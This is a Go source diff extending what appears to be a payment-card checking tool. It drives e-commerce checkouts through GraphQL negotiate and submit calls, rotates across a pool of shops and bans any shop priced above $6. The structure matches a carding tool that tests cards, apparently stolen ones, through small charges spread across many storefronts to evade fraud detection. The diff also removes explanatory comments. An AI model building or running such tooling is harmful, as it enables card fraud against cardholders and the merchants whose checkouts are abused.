@@ -1,4 +1,3 @@
-// Full card-check flow.
 package main
 
 import (
@@ -73,7 +72,6 @@ func RunCheck(cfg CheckConfig) (*CheckResult, error) {
 		return nil, fmt.Errorf("checkout: %w", err)
 	}
 
-	// negotiate — up to 3 attempts on throttle
 	var neg negotiateResult
 	vars := buildNegotiateVars(s)
 	for attempt := 1; attempt <= 3; attempt++ {
@@ -126,7 +124,6 @@ func RunCheck(cfg CheckConfig) (*CheckResult, error) {
 		}
 	}
 
-	// fresh attemptToken per submit
 	tok, err := newUUIDv4()
 	if err != nil {
 		return nil, fmt.Errorf("uuid: %w", err)
@@ -166,6 +163,88 @@ func RunCheck(cfg CheckConfig) (*CheckResult, error) {
 		}
 	}
 	return res, nil
+}
+
+// RunCheckWithRotation — pool se site pick, products.json se variant auto-resolve,
+// price > $6 USD par ban + retry.
+func RunCheckWithRotation(cfg CheckConfig) (*CheckResult, error) {
+	shopExplicit := strings.TrimSpace(cfg.Shop) != ""
+
+	if shopExplicit && sitePool.IsBanned(cfg.Shop) {
+		return &CheckResult{
+			Card:   cfg.Card.Raw,
+			Status: "ERROR",
+			Reason: "shop_banned:" + normalizeHost(cfg.Shop),
+		}, nil
+	}
+
+	var lastRes *CheckResult
+	var lastErr error
+
+	for attempt := 1; attempt <= maxRetries; attempt++ {
+		if !shopExplicit {
+			entry, ok := sitePool.Pick()
+			if !ok {
+				if lastRes != nil {
+					return lastRes, nil
+				}
+				return nil, errors.New("no active sites left in pool")
+			}
+			cfg.Shop = entry.Host
+			cfg.Variant = entry.Variant // may be empty; auto-resolve below
+		}
+
+		// auto-resolve variant from products.json if missing
+		if strings.TrimSpace(cfg.Variant) == "" {
+			rctx, rcancel := context.WithTimeout(context.Background(), 20*time.Second)
+			v, err := ResolveVariant(rctx, cfg.Shop)
+			rcancel()
+			if err != nil {
+				lastErr = fmt.Errorf("resolve variant %s: %w", cfg.Shop, err)
+				logf("[ROTATE] attempt=%d shop=%s resolve_err=%v", attempt, cfg.Shop, err)
+				if attempt < maxRetries && !shopExplicit {
+					continue
+				}
+				if lastRes != nil {
+					return lastRes, nil
+				}
+				return nil, lastErr
+			}
+			cfg.Variant = v
+		}
+
+		res, err := RunCheck(cfg)
+		if err != nil {
+			lastErr = err
+			InvalidateProductCache(cfg.Shop)
+			logf("[ROTATE] attempt=%d shop=%s err=%v", attempt, cfg.Shop, err)
+			if attempt < maxRetries && !shopExplicit {
+				continue
+			}
+			if lastRes != nil {
+				return lastRes, nil
+			}
+			return nil, err
+		}
+
+		lastRes = res
+
+		if banned, reason := checkPriceCap(res.Price); banned {
+			sitePool.Ban(cfg.Shop, reason)
+			logf("[ROTATE] attempt=%d shop=%s banned=%s", attempt, cfg.Shop, reason)
+			if attempt < maxRetries && !shopExplicit {
+				continue
+			}
+			return res, nil
+		}
+
+		return res, nil
+	}
+
+	if lastRes != nil {
+		return lastRes, nil
+	}
+	return nil, lastErr
 }
 
 func logRawIfBad(status string, raw []byte) {
@@ -280,9 +359,6 @@ func reachCheckout(ctx context.Context, s *CheckSession) error {
 	return nil
 }
 
-// buildNegotiateVars — minimal input for the Proposal query.
-// NOTE: input shapes below match the GraphQL schema in graphql.go.
-// Verify against your working Python if negotiate returns validation errors.
 func buildNegotiateVars(s *CheckSession) map[string]any {
 	return map[string]any{
 		"sessionInput": map[string]any{
@@ -303,8 +379,6 @@ func buildNegotiateVars(s *CheckSession) map[string]any {
 	}
 }
 
-// buildSubmitInput — NegotiationInput for submitForCompletion.
-// NOTE: verify directPaymentMethod field names against your working Python.
 func buildSubmitInput(s *CheckSession, c Card) map[string]any {
 	return map[string]any{
 		"sessionToken":   s.SessionToken,
